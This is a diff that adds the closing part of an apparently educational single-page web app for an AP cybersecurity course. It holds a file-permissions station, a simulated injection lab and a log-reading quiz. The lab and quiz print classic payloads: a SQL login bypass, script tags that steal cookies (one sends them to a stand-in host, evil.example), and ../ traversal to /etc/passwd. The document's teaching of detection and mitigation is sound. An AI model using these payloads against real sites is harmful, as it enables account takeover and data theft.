+  if(mt){S.v=mt[1].split('').map(Number);return `<div class="fb good">Set permissions to ${mt[1]}.</div>`}
+  mt=cmd.match(/^chmod\s+([ugoa]+)([+\-=])([rwx]+)(\s+\S+)?$/);
+  if(mt){const who=mt[1].includes('a')?[0,1,2]:[...mt[1]].map(c=>({u:0,g:1,o:2})[c]),bits=[...mt[3]].reduce((a,c)=>a|({r:4,w:2,x:1})[c],0);
+   who.forEach(k=>{if(mt[2]==='+')S.v[k]|=bits;else if(mt[2]==='-')S.v[k]&=~bits;else S.v[k]=bits});return `<div class="fb good">Ran <code>${esc(cmd)}</code>.</div>`}
+  return `<div class="fb bad">That command didn't work. Use <code>chmod 640 ${esc(m.f)}</code> or <code>chmod g-w ${esc(m.f)}</code>.</div>`},
+ bind(){stage.querySelectorAll('.pb').forEach(b=>b.onclick=()=>{S.v[+b.dataset.k]^=+b.dataset.b;S.cmdMsg='';show()});
+  const c=$('cmd');c.onkeydown=e=>{if(e.key==='Enter'){S.cmdMsg=this.run(c.value);show();$('cmd').focus()}};
+  panel.querySelectorAll('[data-m]').forEach(b=>b.onclick=()=>{S.m=+b.dataset.m;this.load();show()});
+  $('preset').onclick=()=>{this.load();show()};$('pnext2').onclick=()=>{S.m=(S.m+1)%PMS.length;this.load();show()};
+  if(S.v.join('')===PMS[S.m].want){S.solved.add(S.m);if(S.solved.size===PMS.length)finish('perm')}},
+ tip:{what:'Access control decides who can do what to a file. In Linux, each file shows rwx three times: for the owner, the group, and everyone else. Give people only the access they need (least privilege).',ask:'Who owns this file? Who really needs to read it? Who really needs to change it? Should anyone be able to run it?',exam:'The free-response question shows ls -l output. Be ready to explain what a permission string means for owner, group, and others, suggest a safer setting, and write the chmod command (number or letter form).',
+  words:[['chmod','the command that changes permissions.'],['rwx','read, write, execute (run).'],['Least privilege','only as much access as needed.'],['RBAC','role-based access: permissions by job role.']]}
+});
+
+/* ---------- 8. Injection Lab (Unit 5.1.B, 5.5.B) ---------- */
+ST.push({id:'inject',unit:5,name:'Injection Lab',skill:'Mitigate Risk',topics:'5.1.B, 5.5.B',
+ ic:'<g class="ik"><path d="M8 26l18-18M20 6l8 8M6 28l4-4"/><path d="M14 14l6 6"/></g>',
+ init(){S={tab:'sql',u:'',p:'',san:false,c:'',path:'logo.png',seen:new Set()}},
+ clean(s){return s.replace(/['";]|--/g,'')},
+ stage(){const tabs=`<div class="tabs" role="tablist">${[['sql','SQL injection'],['xss','Cross site scripting'],['path','Directory traversal']].map(([k,l])=>`<button class="tab" role="tab" data-t="${k}" aria-selected="${S.tab===k}">${l}</button>`).join('')}</div>
+  <label class="chk"><input type="checkbox" id="san" ${S.san?'checked':''}> Turn on input sanitization (remove dangerous characters)</label>`;let body='';
+  if(S.tab==='sql'){const u=S.san?this.clean(S.u):S.u,p=S.san?this.clean(S.p):S.p;const inj=/'.*\bor\b.*=|'\s*--/i.test(u+' '+p)&&!S.san,quote=!inj&&!S.san&&/'/.test(u+p);
+   let res;if(inj){res='<div class="fb bad"><b>Logged in as admin!</b> The quote mark ended the name early. <code>OR \'1\'=\'1\'</code> is always true, and <code>--</code> turned the rest into a comment. The database returned EVERY user.</div>';S.seen.add('sqlhit')}
+   else if(quote)res='<div class="fb bad"><b>Database error: unclosed quote.</b> Attackers use errors like this to learn how the app works.</div>';
+   else if(u==='jamie'&&p==='pass123')res='<div class="fb good">Logged in as jamie. That\'s a normal, honest login.</div>';
+   else res=S.u||S.p?`<div class="fb info">No user matched. Login failed.${S.san&&/['";-]/.test(S.u+S.p)?' Sanitization removed the dangerous characters, so the trick did nothing.':''}</div>`:'';
+   if(S.san&&/'/.test(S.u+S.p))S.seen.add('sqlsafe');
+   body=`<p class="lead">This login form builds a database question (an SQL query) from what you type. Your typing is shown in <span style="background:#1450d2;color:#fff;padding:0 4px;border-radius:3px">blue</span>.</p>
+   <div class="form"><input id="su" placeholder="username" value="${esc(S.u)}" aria-label="Username" spellcheck="false"><input id="sp" placeholder="password" value="${esc(S.p)}" aria-label="Password" spellcheck="false"></div>
+   <div class="small" style="margin-top:12px">The query the app sends to the database</div><div class="code">SELECT * FROM users WHERE name='<span class="u">${esc(u)}</span>' AND pass='<span class="u">${esc(p)}</span>';</div>${res}`}
+  if(S.tab==='xss'){const bad=/<\s*script/i.test(S.c);if(bad&&!S.san)S.seen.add('xsshit');if(bad&&S.san)S.seen.add('xsssafe');
+   const shown=S.san?S.c.replace(/<[^>]*>/g,''):S.c;
+   body=`<p class="lead">A comment box on a school website. Whatever you post is shown to every visitor.</p><textarea class="ta" id="xc" placeholder="Write a comment" aria-label="Comment">${esc(S.c)}</textarea>
+   <div class="small" style="margin-top:12px">What visitors' browsers receive</div><div class="code">&lt;div class="comment"&gt;${S.c?`<span class="${bad&&!S.san?'x':'u'}">${esc(shown)}</span>`:''}&lt;/div&gt;</div>
+   ${bad&&!S.san?'<div class="fb bad"><b>Stored XSS!</b> That &lt;script&gt; tag would run in the browser of every person who views the page. It could steal their login cookies. (This lab only shows it. Nothing actually runs.)</div>':bad?'<div class="fb good">Sanitization stripped the tags. The comment is plain text now and can\'t run.</div>':''}`}
+  if(S.tab==='path'){let raw=S.path,v=S.san?raw.replace(/\.\.\/?/g,''):raw;const parts=['var','www','images'];for(const seg of v.split('/')){if(seg==='..')parts.pop();else if(seg&&seg!=='.')parts.push(seg)}const full='/'+parts.join('/'),out=!full.startsWith('/var/www/');
+   if(out)S.seen.add('pathhit');if(S.san&&/\.\./.test(raw))S.seen.add('pathsafe');
+   body=`<p class="lead">The site loads pictures with a URL like <code>/images/logo.png</code>. The server adds your file name to its pictures folder.</p><div class="term"><span>GET /images/</span><input id="pi" value="${esc(S.path)}" aria-label="File name" spellcheck="false" autocomplete="off"></div>
+   <div class="small" style="margin-top:12px">File the server actually opens</div><div class="code">${out?`<span class="x">${esc(full)}</span>`:esc(full)}</div>
+   ${out?`<div class="fb bad"><b>Directory traversal!</b> Each <code>../</code> climbs up one folder. The attacker escaped the web folder and reached ${esc(full)}${full==='/etc/passwd'?', which lists every username on the server':''}.</div>`:S.san&&/\.\./.test(raw)?'<div class="fb good">Sanitization removed the ../ so the request stays inside the pictures folder.</div>':''}`}
+  return `<h2>Injection Lab</h2>${tabs}${body}`},
+ panel(){const n=['sqlhit','sqlsafe','xsshit','xsssafe','pathhit','pathsafe'].filter(k=>S.seen.has(k)).length;if(n===6)finish('inject');
+  const tries={sql:[["' OR '1'='1' --",'anything','The classic trick'],['jamie','pass123','A normal login']],xss:[['<script>steal(document.cookie)<\/script>','','A script tag'],['Great game last night!','','A normal comment']],path:[['../../../etc/passwd','','Climb out of the folder'],['logo.png','','A normal picture']]}[S.tab];
+  return `<h2>Your mission</h2><div class="mission"><b>Break it, then fix it</b>For each tab: make the attack work, then turn on sanitization and watch it fail.</div><div class="prog"><i style="width:${n/6*100}%"></i></div><p><b>${n} of 6</b> done</p>
+  <p class="small">Try typing these:</p><div class="opts">${tries.map(t=>`<button class="opt" data-a="${esc(t[0])}" data-b="${esc(t[1])}"><span class="mono" style="font-size:14px">${esc(t[0])}</span><br><span class="small">${t[2]}</span></button>`).join('')}</div>
+  <p class="small" style="margin-top:12px">This is a safe simulation. No real website or database is involved.</p>`},
+ bind(){stage.querySelectorAll('[data-t]').forEach(b=>b.onclick=()=>{S.tab=b.dataset.t;show()});$('san').onchange=e=>{S.san=e.target.checked;show()};
+  const keep=(id,fn)=>{const el=$(id);if(!el)return;el.oninput=()=>{fn(el.value);const pos=el.selectionStart;show();const n=$(id);n.focus();try{n.setSelectionRange(pos,pos)}catch(e){}}};
+  keep('su',v=>S.u=v);keep('sp',v=>S.p=v);keep('xc',v=>S.c=v);keep('pi',v=>S.path=v);
+  panel.querySelectorAll('[data-a]').forEach(b=>b.onclick=()=>{if(S.tab==='sql'){S.u=b.dataset.a;S.p=b.dataset.b}else if(S.tab==='xss')S.c=b.dataset.a;else S.path=b.dataset.a;show()})},
+ tip:{what:'Injection attacks type something sneaky into a form or URL so the app treats it as a command instead of plain text. The fix is to check and clean every input (validation and sanitization).',ask:'Does this app trust whatever the user types? Are quotes, <script> tags, or ../ removed or rejected before use?',exam:'Recognize each attack in a log: SQL injection shows quotes, OR 1=1, or --. XSS shows <script> tags. Directory traversal shows ../ in the URL. Buffer overflow shows extremely long input. The countermeasure for all of them is input sanitization.',
+  words:[['SQL','the language apps use to ask a database for data.'],['Sanitization','cleaning input by removing dangerous characters.'],['XSS','sneaking a script into a page other people view.'],['Directory traversal','using ../ to climb into folders you shouldn\'t reach.']]}
+});
+
+/* ---------- 9. Log Detective (detect skills, Units 1–5) ---------- */
+const CASES=[
+{u:1,t:'Game account logins. You only play on evenings and weekends.',lines:['Sat Apr 18 10:43  208.104.29.211','Sun Apr 19 20:51  208.104.29.211','Tue Apr 21 18:34  208.104.29.211','Wed Apr 22 11:13  142.54.195.17','Sat Apr 25 13:21  208.104.29.211','Mon Apr 27 10:07  142.54.195.17','Wed Apr 29 19:12  208.104.29.211'],bad:[3,5],opt:['Someone else is logging in to your account','A jamming attack','Normal activity','SQL injection'],a:0,why:'Weekday school-hour logins from a different IP address (142.54.195.17) don\'t match your habits.'},
+{u:2,t:'Badge door to the server room. Doors normally stay open about 4 seconds.',lines:['08:02:11 badge 1043 (R. Ortiz)  door open 4s','08:15:40 badge 2210 (K. Lee)    door open 3s','09:31:05 badge 1043 (R. Ortiz)  door open 19s','10:02:44 badge 3388 (T. Shah)   door open 4s'],bad:[2],opt:['Card cloning','Tailgating or piggybacking','Dumpster diving','Shoulder surfing'],a:1,why:'One badge, but the door stayed open almost 5 times longer than normal. A second person probably slipped in.'},
+{u:3,t:'Network log from the default gateway.',lines:['08:01:14 ARP Reply: 192.168.1.13 is-at 00:01:5e:00:fc:16','08:40:22 ARP Reply: 192.168.1.20 is-at 00:1a:2b:3c:4d:5e','09:14:15 ARP Reply: 192.168.1.13 is-at 00:3b:cc:5e:ee:01','09:14:16 ARP Reply: 192.168.1.13 is-at 00:3b:cc:5e:ee:01'],bad:[2,3],opt:['MAC flooding','ARP poisoning','Evil twin','Smurf attack'],a:1,why:'The same IP address (192.168.1.13) suddenly points to a different MAC address. Someone is pretending to be that device to intercept its traffic.'},
+{u:3,t:'Traffic summary, one line per second.',lines:['10:00:01 ICMP echo -> 192.168.1.255 (broadcast)  src 10.0.0.7  x3','10:00:02 ICMP echo -> 192.168.1.255 (broadcast)  src 10.0.0.7  x2,410','10:00:03 ICMP echo -> 192.168.1.255 (broadcast)  src 10.0.0.7  x5,880','10:00:03 ICMP reply flood -> 10.0.0.7  x57,200'],bad:[1,2,3],opt:['ARP poisoning','DNS poisoning','Smurf attack (a type of DoS)','Password spraying'],a:2,why:'A huge jump in ICMP requests sent to the broadcast address, so every device replies to the victim at once.'},
+{u:3,t:'Wireless scan at the coffee shop.',lines:['SSID: Sunshine Coffee Wi-Fi   WPA3   -48 dBm','SSID: Sunshine Coffee WiFi    OPEN   -31 dBm','SSID: Bookstore-Guest         WPA2   -70 dBm'],bad:[1],opt:['Jamming','Evil twin','War driving','MAC flooding'],a:1,why:'A near-copy of the real network name, with no password and a very strong signal (someone close by). Classic evil twin.'},
+{u:4,t:'Authentication log on a server.',lines:['14:21:01 Failed login for user admin from 203.0.113.25','14:21:02 Failed login for user root from 203.0.113.25','14:21:03 Failed login for user test from 203.0.113.25','14:21:04 Failed login for user guest from 203.0.113.25','14:22:15 Accepted password for jprice from 192.168.1.50'],bad:[0,1,2,3],opt:['Credential stuffing with default usernames','Directory traversal','Normal admin work','Buffer overflow'],a:0,why:'One outside IP tries default account names (admin, root, test, guest) one second apart. That pattern is credential stuffing.'},
+{u:4,t:'Authentication log for the student portal.',lines:['07:58:10 Failed password for amorales from 45.33.21.9','07:58:10 Failed password for bkim from 45.33.21.9','07:58:11 Failed password for cjones from 45.33.21.9','07:58:11 Failed password for dpatel from 45.33.21.9','08:05:42 Accepted password for bkim from 10.1.4.22'],bad:[0,1,2,3],opt:['Password spraying','Brute force on one account','Evil twin','Logic bomb'],a:0,why:'Many DIFFERENT users tried within seconds from one IP. Spraying tries one common password on lots of accounts.'},
+{u:5,t:'Web form input log.',lines:['name=jamie&pass=*****','name=priya&pass=*****',"name=' OR '1'='1' --&pass=x",'name=leo&pass=*****'],bad:[2],opt:['Cross site scripting','SQL injection','Directory traversal','Buffer overflow'],a:1,why:"A quote mark, OR '1'='1', and a double dash (--) are SQL control characters."},
+{u:5,t:'Web server access log.',lines:['GET /index.html  200','GET /about.html  200','GET ../../../../etc/passwd  403','GET ../../../etc/shadow  403'],bad:[2,3],opt:['SQL injection','Directory traversal','Cross site scripting','Smurf attack'],a:1,why:'Repeated ../ tries to climb out of the web folder to reach system files like /etc/passwd.'},
+{u:5,t:'Forum post log.',lines:['user=kai  post="Who has notes for Unit 3?"','user=mo   post="Thanks!"','user=zz9  post="Nice!<script>fetch(\'//evil.example/?c=\'+document.cookie)<\/script>"'],bad:[2],opt:['Stored cross site scripting (XSS)','ARP poisoning','Password spraying','Normal posts'],a:0,why:'A <script> tag hidden in a post would run for everyone who views it and send their cookies away.'},
+{u:5,t:'Web request sizes. Normal URLs are under 100 characters.',lines:['GET /search?q=robots          len=28','GET /search?q=AAAAAAAAAAAA…   len=8,412','GET /search?q=history         len=29'],bad:[1],opt:['Buffer overflow attempt','DNS poisoning','Evil twin','Tailgating'],a:0,why:'An extremely long input string trying to overflow the memory set aside for it.'}
+];
+ST.push({id:'logs',unit:0,name:'Log Detective',skill:'Detect Attacks',topics:'1.2, 2.4, 3.5, 4.4, 5.6',
+ ic:'<g class="ik"><circle cx="14" cy="13" r="8"/><path d="M20 19l9 9M10 13h8M14 9v8"/></g>',
+ init(){S={i:0,mark:new Set(),pick:null,checked:false,score:0,answered:0}},
+ list(){return CASES.filter(c=>!unit||c.u===unit)},
+ stage(){const L=this.list();if(S.i>=L.length)S.i=0;const c=L[S.i];
+  return `<h2>Log Detective</h2><p class="lead">Case ${S.i+1} of ${L.length} · Unit ${c.u}. Click the log lines that look suspicious, then name the attack in the panel.</p><div class="case" style="font-size:16px">${esc(c.t)}</div>
+  <div class="log">${c.lines.map((l,k)=>{let cl=S.mark.has(k)?'mark':'';if(S.checked)cl=c.bad.includes(k)?'right':S.mark.has(k)?'wrong':'';return `<button class="${cl}" data-k="${k}" aria-pressed="${S.mark.has(k)}">${esc(l)}</button>`}).join('')}</div><div id="lfb"></div>`},
+ panel(){const L=this.list(),c=L[S.i]||L[0];
+  return `<h2>Your mission</h2><div class="mission"><b>Find the indicators of compromise</b>Mark the evidence lines and pick the attack. ${unit?'Showing Unit '+unit+' cases.':'Use the unit buttons to focus on one unit.'}</div><div class="prog"><i style="width:${Math.min(100,S.answered/CASES.length*100)}%"></i></div><p><b>${S.score}</b> correct out of <b>${S.answered}</b> answered</p>
+  <div class="opts">${c.opt.map((o,k)=>`<button class="opt${S.checked?(k===c.a?' yes':k===S.pick?' no':''):k===S.pick?' sel':''}" data-o="${k}">${esc(o)}</button>`).join('')}</div>
+  <div class="btns"><button class="btn g" id="lcheck" ${S.pick==null||S.checked?'disabled':''}>Check</button><button class="btn b" id="lnext" ${S.checked?'':'disabled'}>Next case</button></div>`},
+ bind(){const L=this.list(),c=L[S.i];
+  stage.querySelectorAll('[data-k]').forEach(b=>b.onclick=()=>{if(S.checked)return;const k=+b.dataset.k;S.mark.has(k)?S.mark.delete(k):S.mark.add(k);b.classList.toggle('mark');b.setAttribute('aria-pressed',S.mark.has(k))});
+  panel.querySelectorAll('[data-o]').forEach(b=>b.onclick=()=>{if(S.checked)return;S.pick=+b.dataset.o;panel.innerHTML=this.panel();this.bind()});
+  $('lcheck').onclick=()=>{S.checked=true;S.answered++;const ok=S.pick===c.a;if(ok)S.score++;const hit=c.bad.filter(k=>S.mark.has(k)).length;show();
+   $('lfb').innerHTML=`<div class="fb ${ok?'good':'bad'}"><b>${ok?'Correct!':'Not quite.'}</b> It's <b>${esc(c.opt[c.a])}</b>. ${esc(c.why)}</div><div class="fb info">You marked ${hit} of ${c.bad.length} evidence lines${S.mark.size>hit?` and ${S.mark.size-hit} normal line${S.mark.size-hit>1?'s':''}`:''}. Green lines are the real evidence.</div>`;
+   if(S.answered>=CASES.length&&S.score/S.answered>=.7)finish('logs')};
+  $('lnext').onclick=()=>{S.i=(S.i+1)%L.length;S.mark=new Set();S.pick=null;S.checked=false;show()}},
+ tip:{what:'Every device keeps logs: records of logins, traffic, and requests. Defenders read logs to find clues that an attack happened. These clues are called indicators of compromise (IoCs).',ask:'What is normal here? What breaks the pattern: a strange time, a new IP address, a burst of failures, odd characters?',exam:'Detect Attacks is 25–40% of the multiple-choice section, and the free-response asks you to point to specific log lines as evidence. Always quote the line, the IP address, or the time.',
+  words:[['Log file','a record of events on a system.'],['IoC','evidence that an attack happened.'],['IP address','the number that identifies a device on a network.'],['Baseline','what normal activity looks like.']]}
+});
+
+/* ======================================================================
+   SHELL
+   ====================================================================== */
+function units(){$('units').innerHTML=UNAME.map((n,i)=>`<button class="uc" data-u="${i}" aria-pressed="${unit===i}">${i?'Unit '+i+': ':''}${n}</button>`).join('')}
+function tiles(){$('tiles').innerHTML=ST.filter(s=>!unit||s.unit===unit||s.unit===0).map(s=>`<button class="tb" data-s="${s.id}" aria-pressed="${s.id===cur}"><span class="un" style="background:${s.unit?UCOL[s.unit]:'#fff'}">${s.unit?'U'+s.unit:'All'}</span>${done[s.id]?'<span class="ok">Done</span>':''}<svg viewBox="0 0 34 30" aria-hidden="true">${s.ic}</svg>${s.name}</button>`).join('')}
+function stats(){const s=ST.find(x=>x.id===cur),n=Object.keys(done).filter(k=>ST.some(x=>x.id===k)).length;
+  $('stats').innerHTML=[['Skill',s.skill,'AP skill category'],['Topics',s.topics,'from the course description'],['Unit',s.unit?'Unit '+s.unit:'Units 1–5',s.unit?UNAME[s.unit]:'mixed cases'],['Stations done',n+' of '+ST.length,'saved on this device']].map(t=>`<div class="st"><small>${t[0]}</small><strong>${esc(t[1])}</strong><em>${esc(t[2])}</em></div>`).join('')}
+function tip(){const s=ST.find(x=>x.id===cur),t=s.tip;
+  $('tip').innerHTML=`<h2>${s.name}</h2><p><span class="lb">In plain words:</span> ${esc(t.what)}</p><p><span class="lb">Ask yourself:</span> ${esc(t.ask)}</p><p style="grid-column:1/-1"><span class="lb">On the AP exam:</span> ${esc(t.exam)}</p><div class="words">${t.words.map(w=>`<div><b>${esc(w[0])}:</b> ${esc(w[1])}</div>`).join('')}</div>`}
+const inited={},saved={};
+function show(){const s=ST.find(x=>x.id===cur);stage.innerHTML=s.stage();panel.innerHTML=s.panel();s.bind();}
+function open(id){if(cur)saved[cur]=S;cur=id;const s=ST.find(x=>x.id===id);if(saved[id])S=saved[id];else s.init();tiles();stats();tip();show();try{if(location.hash.slice(1)!==id)history.replaceState(null,'','#'+id)}catch(e){}}
+$('tiles').addEventListener('click',e=>{const b=e.target.closest('[data-s]');if(b)open(b.dataset.s)});
+$('units').addEventListener('click',e=>{const b=e.target.closest('[data-u]');if(!b)return;unit=+b.dataset.u;units();const vis=ST.filter(s=>!unit||s.unit===unit||s.unit===0);if(!vis.some(s=>s.id===cur))open(vis[0].id);else{tiles();if(cur==='logs'){S.i=0;S.mark=new Set();S.pick=null;S.checked=false;show()}}});
+window.addEventListener('hashchange',()=>{const h=location.hash.slice(1);if(ST.some(s=>s.id===h)&&h!==cur)open(h)});
+units();const h0=location.hash.slice(1);open(ST.some(s=>s.id===h0)?h0:'phish');
+}
+</script>
+</body>
+</html>
